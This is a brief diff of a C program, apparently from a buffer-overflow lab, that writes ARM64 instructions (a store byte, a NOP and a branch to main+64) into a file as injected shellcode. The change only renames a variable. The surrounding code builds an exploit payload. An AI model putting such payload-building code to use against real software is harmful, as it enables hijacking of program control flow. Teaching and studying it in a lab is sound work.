@@ -33,8 +33,8 @@ int main(void) {
     uiData = MiniAssembler_strb(1, 0);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
-    unsigned int nop_instr = 0xd503201f; 
-    fwrite(&nop_instr, sizeof(unsigned int), 1, psFile);
+    uiData = 0xd503201f; 
+    fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
     /* 4. b 0x40089c (<main+64>) */
     pc_addr = shellcode_addr + 3U * sizeof(unsigned int);
